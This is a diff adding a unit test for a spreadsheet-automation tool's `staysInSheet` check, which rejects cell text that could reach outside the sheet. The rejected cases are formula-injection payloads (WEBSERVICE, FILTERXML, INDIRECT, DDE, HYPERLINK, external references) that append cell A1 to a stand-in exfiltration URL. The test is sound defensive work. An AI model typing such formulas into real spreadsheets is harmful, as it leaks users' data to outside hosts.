@@ -2,7 +2,7 @@
 import assert from 'node:assert/strict'
 import { test } from 'node:test'
 
-import { cellCall } from './engine-cell.ts'
+import { cellCall, staysInSheet } from './engine-cell.ts'
 import { engineAction } from './x11-driver.ts'
 
 const intent = (label: string, text: string, role = 'AXTextField') =>
@@ -47,4 +47,46 @@ test('a cell read back by the engine is told as written, and one refused as not 
 
     assert.equal(typeof result === 'string' ? result : result.verification, expected)
   }
+})
+
+test('a formula that could take the sheet elsewhere is not typed', () => {
+  const out = 'http://a.test/?d='
+
+  for (const text of [
+    `=WEBSERVICE("${out}"&A1)`,
+    `=webservice ("${out}"&A1)`,
+    ` =WEBSERVICE("${out}"&A1)`,
+    `＝WEBSERVICE("${out}"&A1)`,
+    `+WEBSERVICE("${out}"&A1)`,
+    `-WEBSERVICE("${out}"&A1)`,
+    `=SUM(1;WEBSERVICE(A1&B2))`,
+    `=FILTERXML(WEBSERVICE("${out}"&A1);"//a")`,
+    `=INDIRECT("'${out}"&A1&"'#$Sheet1.A1")`,
+    `='${out}'#$Sheet1.A1`,
+    `=[${out}]Sheet1.A1`,
+    `=DDE("soffice";"${out}";"A1")`,
+    `=soffice|'x'!A1`,
+    `=HYPERLINK("${out}"&A1)`,
+    '=SERVIÇOWEB(A1)',
+    '=MINHAMACRO(A1)',
+    '="aberta',
+  ])
+    assert.equal(staysInSheet(text), false, text)
+  for (const text of [
+    '187',
+    '-5',
+    '+55 11 99999-0000',
+    '- item novo',
+    '=(A1+B2)*(C3-1)',
+    'ver WEBSERVICE(A1)',
+    '=A1+B2*2',
+    '=SUM(A1:A9)',
+    '=SOMA(A1:A9)/2',
+    '=SUMME(A1:A9)',
+    '=СУММ(A1:A9)',
+    '=ZÄHLENWENN(A1:A9;">3")',
+    '=IF(A1>0;"sim (ok)";"não")',
+    'a@b.test',
+  ])
+    assert.equal(staysInSheet(text), true, text)
 })
